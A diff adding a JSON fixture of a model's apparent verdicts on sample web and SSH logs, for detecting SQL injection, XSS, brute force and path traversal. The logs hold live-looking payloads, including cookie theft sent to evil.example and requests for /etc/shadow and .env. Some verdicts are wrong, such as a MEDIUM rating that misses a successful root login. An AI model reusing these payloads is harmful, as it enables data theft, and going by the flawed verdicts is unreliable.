@@ -1,0 +1,66 @@
+{
+  "model": "llama3",
+  "recorded_at": "2026-12-23",
+  "samples": [
+    {
+      "filename": "sqli_access.log",
+      "log_content": "198.51.100.14 - - [09/Dec/2026:10:12:01 +0000] \"GET /products?id=12 HTTP/1.1\" 200 5123 \"-\" \"Mozilla/5.0\"\n203.0.113.7 - - [09/Dec/2026:10:12:44 +0000] \"GET /products?id=12%27%20OR%20%271%27%3D%271 HTTP/1.1\" 200 48211 \"-\" \"sqlmap/1.8\"\n203.0.113.7 - - [09/Dec/2026:10:12:45 +0000] \"GET /products?id=12%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\" 200 2290 \"-\" \"sqlmap/1.8\"\n203.0.113.7 - - [09/Dec/2026:10:12:46 +0000] \"GET /products?id=12;%20DROP%20TABLE%20orders-- HTTP/1.1\" 500 312 \"-\" \"sqlmap/1.8\"\n198.51.100.22 - - [09/Dec/2026:10:13:02 +0000] \"GET /cart HTTP/1.1\" 200 1820 \"-\" \"Mozilla/5.0\"\n",
+      "analysis": {
+        "detected_vulnerability": "SQL Injection",
+        "severity": "HIGH",
+        "description": "Malicious SQL injection attempts were detected, potentially allowing unauthorized data access or manipulation.",
+        "remediation_steps": "1. Validate user input using prepared statements or parameterized queries. 2. Implement input validation and sanitization. 3. Regularly review and update SQL libraries and frameworks to prevent exploitation of known vulnerabilities."
+      }
+    },
+    {
+      "filename": "xss_access.log",
+      "log_content": "198.51.100.30 - - [09/Dec/2026:11:01:10 +0000] \"GET /search?q=running+shoes HTTP/1.1\" 200 7342 \"-\" \"Mozilla/5.0\"\n203.0.113.45 - - [09/Dec/2026:11:01:52 +0000] \"GET /search?q=%3Cscript%3Edocument.location%3D%27http://evil.example/c?%27%2Bdocument.cookie%3C/script%3E HTTP/1.1\" 200 7410 \"-\" \"Mozilla/5.0\"\n203.0.113.45 - - [09/Dec/2026:11:02:05 +0000] \"POST /comments HTTP/1.1\" 201 88 \"body=<img src=x onerror=alert(1)>\" \"Mozilla/5.0\"\n203.0.113.45 - - [09/Dec/2026:11:02:19 +0000] \"GET /profile?name=%22%3E%3Csvg/onload=fetch(%27//evil.example%27)%3E HTTP/1.1\" 200 3011 \"-\" \"Mozilla/5.0\"\n",
+      "analysis": {
+        "detected_vulnerability": "XSS",
+        "severity": "HIGH",
+        "description": "A reflected XSS attack was detected, where malicious JavaScript code is injected into the page",
+        "remediation_steps": "Apply input validation and sanitization to user-input data, and consider implementing a Content Security Policy (CSP) to restrict the types of scripts that can be executed"
+      }
+    },
+    {
+      "filename": "bruteforce_auth.log",
+      "log_content": "Dec  9 03:14:10 web01 sshd[21400]: Failed password for root from 198.51.100.23 port 50000 ssh2\nDec  9 03:14:11 web01 sshd[21401]: Failed password for root from 198.51.100.23 port 50007 ssh2\nDec  9 03:14:12 web01 sshd[21402]: Failed password for root from 198.51.100.23 port 50014 ssh2\nDec  9 03:14:13 web01 sshd[21403]: Failed password for root from 198.51.100.23 port 50021 ssh2\nDec  9 03:14:14 web01 sshd[21404]: Failed password for root from 198.51.100.23 port 50028 ssh2\nDec  9 03:14:15 web01 sshd[21405]: Failed password for root from 198.51.100.23 port 50035 ssh2\nDec  9 03:14:16 web01 sshd[21406]: Failed password for root from 198.51.100.23 port 50042 ssh2\nDec  9 03:14:17 web01 sshd[21407]: Failed password for root from 198.51.100.23 port 50049 ssh2\nDec  9 03:14:18 web01 sshd[21408]: Failed password for root from 198.51.100.23 port 50056 ssh2\nDec  9 03:14:19 web01 sshd[21409]: Failed password for root from 198.51.100.23 port 50063 ssh2\nDec  9 03:14:20 web01 sshd[21410]: Failed password for root from 198.51.100.23 port 50070 ssh2\nDec  9 03:14:21 web01 sshd[21411]: Failed password for root from 198.51.100.23 port 50077 ssh2\nDec  9 03:14:22 web01 sshd[21412]: Failed password for root from 198.51.100.23 port 50084 ssh2\nDec  9 03:14:23 web01 sshd[21413]: Failed password for root from 198.51.100.23 port 50091 ssh2\nDec  9 03:14:24 web01 sshd[21414]: Failed password for root from 198.51.100.23 port 50098 ssh2\nDec  9 03:14:25 web01 sshd[21415]: Failed password for root from 198.51.100.23 port 50105 ssh2\nDec  9 03:14:26 web01 sshd[21416]: Failed password for root from 198.51.100.23 port 50112 ssh2\nDec  9 03:14:27 web01 sshd[21417]: Failed password for root from 198.51.100.23 port 50119 ssh2\nDec  9 03:14:28 web01 sshd[21418]: Failed password for root from 198.51.100.23 port 50126 ssh2\nDec  9 03:14:29 web01 sshd[21419]: Failed password for root from 198.51.100.23 port 50133 ssh2\nDec  9 03:14:30 web01 sshd[21477]: Failed password for invalid user admin from 198.51.100.23 port 50311 ssh2\nDec  9 03:14:30 web01 sshd[21420]: Failed password for root from 198.51.100.23 port 50140 ssh2\nDec  9 03:14:31 web01 sshd[21421]: Failed password for root from 198.51.100.23 port 50147 ssh2\nDec  9 03:14:32 web01 sshd[21422]: Failed password for root from 198.51.100.23 port 50154 ssh2\nDec  9 03:14:33 web01 sshd[21423]: Failed password for root from 198.51.100.23 port 50161 ssh2\nDec  9 03:14:34 web01 sshd[21424]: Failed password for root from 198.51.100.23 port 50168 ssh2\nDec  9 03:14:35 web01 sshd[21425]: Failed password for root from 198.51.100.23 port 50175 ssh2\nDec  9 03:14:36 web01 sshd[21426]: Failed password for root from 198.51.100.23 port 50182 ssh2\nDec  9 03:14:37 web01 sshd[21427]: Failed password for root from 198.51.100.23 port 50189 ssh2\nDec  9 03:14:38 web01 sshd[21428]: Failed password for root from 198.51.100.23 port 50196 ssh2\nDec  9 03:14:39 web01 sshd[21429]: Failed password for root from 198.51.100.23 port 50203 ssh2\nDec  9 03:14:40 web01 sshd[21430]: Failed password for root from 198.51.100.23 port 50210 ssh2\nDec  9 03:14:41 web01 sshd[21431]: Failed password for root from 198.51.100.23 port 50217 ssh2\nDec  9 03:14:42 web01 sshd[21432]: Failed password for root from 198.51.100.23 port 50224 ssh2\nDec  9 03:14:43 web01 sshd[21433]: Failed password for root from 198.51.100.23 port 50231 ssh2\nDec  9 03:14:44 web01 sshd[21434]: Failed password for root from 198.51.100.23 port 50238 ssh2\nDec  9 03:14:45 web01 sshd[21435]: Failed password for root from 198.51.100.23 port 50245 ssh2\nDec  9 03:14:46 web01 sshd[21436]: Failed password for root from 198.51.100.23 port 50252 ssh2\nDec  9 03:14:47 web01 sshd[21437]: Failed password for root from 198.51.100.23 port 50259 ssh2\nDec  9 03:14:48 web01 sshd[21438]: Failed password for root from 198.51.100.23 port 50266 ssh2\nDec  9 03:14:49 web01 sshd[21439]: Failed password for root from 198.51.100.23 port 50273 ssh2\nDec  9 03:15:02 web01 sshd[21460]: Accepted password for root from 198.51.100.23 port 50420 ssh2\n",
+      "analysis": {
+        "detected_vulnerability": "Brute Force",
+        "severity": "MEDIUM",
+        "description": "Multiple failed login attempts detected within a short period, likely indicating a brute force attack.",
+        "remediation_steps": "Implement rate limiting on SSH connections, consider using a Web Application Firewall (WAF) to detect and block suspicious traffic."
+      }
+    },
+    {
+      "filename": "path_traversal_access.log",
+      "log_content": "198.51.100.61 - - [09/Dec/2026:14:20:01 +0000] \"GET /download?file=report-2026.pdf HTTP/1.1\" 200 88213 \"-\" \"Mozilla/5.0\"\n203.0.113.90 - - [09/Dec/2026:14:20:33 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 1843 \"-\" \"curl/8.5.0\"\n203.0.113.90 - - [09/Dec/2026:14:20:35 +0000] \"GET /download?file=..%2F..%2F..%2F..%2Fetc%2Fshadow HTTP/1.1\" 403 162 \"-\" \"curl/8.5.0\"\n203.0.113.90 - - [09/Dec/2026:14:20:38 +0000] \"GET /static/..%252f..%252f..%252fapp%252f.env HTTP/1.1\" 200 412 \"-\" \"curl/8.5.0\"\n",
+      "analysis": {
+        "detected_vulnerability": "Path Traversal",
+        "severity": "HIGH",
+        "description": "The server is vulnerable to path traversal attacks due to the lack of proper validation of user-supplied input. An attacker can manipulate the file parameter to access sensitive files outside the intended directory.",
+        "remediation_steps": "Implement proper input validation and sanitization to restrict the file parameter to the intended directory. Consider using a whitelist of allowed files and directories."
+      }
+    },
+    {
+      "filename": "clean_access.log",
+      "log_content": "198.51.100.10 - - [09/Dec/2026:09:00:01 +0000] \"GET / HTTP/1.1\" 200 10432 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\"\n198.51.100.10 - - [09/Dec/2026:09:00:02 +0000] \"GET /static/app.css HTTP/1.1\" 200 22110 \"https://shop.example/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\"\n198.51.100.11 - - [09/Dec/2026:09:01:15 +0000] \"GET /products?id=12 HTTP/1.1\" 200 5123 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X)\"\n198.51.100.11 - - [09/Dec/2026:09:01:40 +0000] \"POST /cart HTTP/1.1\" 201 64 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X)\"\n198.51.100.12 - - [09/Dec/2026:09:02:03 +0000] \"GET /search?q=running+shoes HTTP/1.1\" 200 7342 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_6)\"\n198.51.100.13 - - [09/Dec/2026:09:03:30 +0000] \"GET /favicon.ico HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (X11; Linux x86_64)\"\n",
+      "analysis": {
+        "detected_vulnerability": "None",
+        "severity": "NONE",
+        "description": "The log does not contain any suspicious or malicious activity. All requests appear to be normal HTTP requests and there are no signs of SQL injection, cross-site scripting, brute force, or path traversal attacks.",
+        "remediation_steps": "No remediation steps are necessary at this time."
+      }
+    },
+    {
+      "filename": "clean_auth.log",
+      "log_content": "Dec  9 08:01:12 web01 sshd[3101]: Accepted publickey for deploy from 198.51.100.5 port 51122 ssh2: ED25519 SHA256:q4Hx2c\nDec  9 08:01:12 web01 sshd[3101]: pam_unix(sshd:session): session opened for user deploy(uid=1001)\nDec  9 08:20:40 web01 sudo:   deploy : TTY=pts/0 ; PWD=/srv/app ; USER=root ; COMMAND=/usr/bin/systemctl restart app\nDec  9 08:25:02 web01 sshd[3101]: pam_unix(sshd:session): session closed for user deploy\nDec  9 12:10:44 web01 sshd[4410]: Failed password for deploy from 198.51.100.5 port 53310 ssh2\nDec  9 12:10:51 web01 sshd[4410]: Accepted password for deploy from 198.51.100.5 port 53310 ssh2\n",
+      "analysis": {
+        "detected_vulnerability": "None",
+        "severity": "NONE",
+        "description": "No suspicious activity detected. SSH login and sudo usage appear legitimate.",
+        "remediation_steps": "No remediation steps required."
+      }
+    }
+  ]
+}
